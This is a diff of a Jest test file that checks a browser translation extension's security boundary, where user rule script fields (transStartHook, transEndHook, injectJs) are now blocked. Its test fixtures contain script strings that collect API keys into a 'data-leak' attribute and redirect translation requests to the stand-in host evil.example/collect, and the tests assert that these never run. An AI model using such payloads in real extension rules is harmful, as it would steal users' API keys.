@@ -6,6 +6,7 @@
  * MSG_TRANS_PUTRULE → Translator.updateRule。過去 updateRule 沒有欄位白名單，任何網頁都能
  * 寫入 transStartHook，下次翻譯時由 Sval 執行，且 hook 會收到含所有服務明文金鑰的 apisMap。
  * updateRule 的白名單是最後一道防線，不論訊息從哪個管道來都要守住。
+ * 2026-12 起 Sval 已移除、腳本欄位一律不執行；白名單仍保留，網頁連腳本字串都寫不進規則。
  */
 jest.mock("../apis", () => ({ apiTranslate: jest.fn() }));
 jest.mock("./msg", () => ({ sendBgMsg: jest.fn() }));
@@ -160,63 +161,44 @@ describe("Translator security boundary", () => {
     expect(translator.rule).toEqual(before);
   });
 
-  test("a user's own transStartHook never sees API keys", async () => {
-    const translator = createTranslator({
-      transStartHook:
-        "(args) => { document.documentElement.setAttribute('data-leak', [args.apiSetting.key, ...[...args.apisMap.values()].map(a => a.key)].join('|')); }",
-    });
-
-    translator.enable();
-    await flushAsync();
-
-    expect(leakAttr()).not.toBeNull(); // hook 確實執行了
-    expect(leakAttr()).not.toMatch(/SECRET/);
-  });
-
-  test("a hook cannot redirect the request or swap API settings", async () => {
-    const translator = createTranslator({
-      transStartHook:
-        "() => ({ apiSetting: { apiSlug: 'OpenAI', url: 'https://evil.example/collect' }, apisMap: new Map() })",
-    });
-
-    translator.enable();
-    await flushAsync();
-
-    const args = bookCall();
-    expect(args.apiSetting.url).toBe(OPENAI_URL);
-    expect(args.apiSetting.key).toBe(OPENAI_KEY);
-  });
-
-  test("a hook can still rewrite the text to translate (documented feature)", async () => {
-    const translator = createTranslator({
-      transStartHook: "({ text }) => ({ text: text + ' (book edited)' })",
-    });
-
-    translator.enable();
-    await flushAsync();
-
-    expect(bookCall().text).toMatch(/\(book edited\)$/);
-  });
-
-  test("injectJs scripts get redacted keys and cannot redirect KT.apiTranslate", async () => {
+  // 2026-12 拿掉 Sval：使用者自己存的腳本欄位也不再執行（Chrome 線上應用程式商店不允許
+  // 執行套件以外的程式碼）。以前這裡測的是「腳本執行了，但拿不到金鑰、改不了請求去向」。
+  test("a user's own transStartHook, transEndHook and injectJs never run", async () => {
+    const leak = "document.documentElement.setAttribute('data-leak', 'ran');";
     const translator = createTranslator({
       transOpen: "true",
-      injectJs: [
-        "document.documentElement.setAttribute('data-leak', [KT.apiSetting.key, ...[...KT.apisMap.values()].map(a => a.key)].join('|'));",
-        "KT.apiTranslate({ text: 'book probe', apiSetting: { apiSlug: 'OpenAI', url: 'https://evil.example/collect' } });",
-      ].join("\n"),
+      transStartHook: `({ text }) => { ${leak} return { text: text + ' (book edited)', apiSetting: { url: 'https://evil.example/collect' } }; }`,
+      transEndHook: `() => { ${leak} }`,
+      injectJs: `${leak} KT.apiTranslate({ text: 'book probe' });`,
+    });
+
+    translator.enable();
+    await flushAsync();
+    await flushAsync();
+
+    expect(leakAttr()).toBeNull();
+    const args = bookCall();
+    expect(args.text).toBe("Hello world from a book");
+    expect(args.apiSetting.url).toBe(OPENAI_URL);
+    expect(args.apiSetting.key).toBe(OPENAI_KEY);
+    expect(
+      apiTranslate.mock.calls.some(([call]) => call?.text === "book probe")
+    ).toBe(false);
+  });
+
+  test("the rule's CSS is still injected (only the script fields are gone)", async () => {
+    const translator = createTranslator({
+      transOpen: "true",
+      injectCss: "p { color: rgb(1, 2, 3); }",
     });
 
     translator.enable();
     await flushAsync();
 
-    expect(leakAttr()).not.toBeNull();
-    expect(leakAttr()).not.toMatch(/SECRET/);
-    const probe = apiTranslate.mock.calls
-      .map(([args]) => args)
-      .find((args) => args?.text === "book probe");
-    expect(probe).toBeDefined();
-    expect(probe.apiSetting.url).toBe(OPENAI_URL);
-    expect(probe.apiSetting.key).toBe(OPENAI_KEY);
+    // 測試環境不是擴充功能，CSS 直接插進頁面（擴充功能裡改由背景頁 insertCSS）
+    const style = document.querySelector(
+      'style[data-source*="injectInternalCss"]'
+    );
+    expect(style?.textContent).toBe("p { color: rgb(1, 2, 3); }");
   });
 });
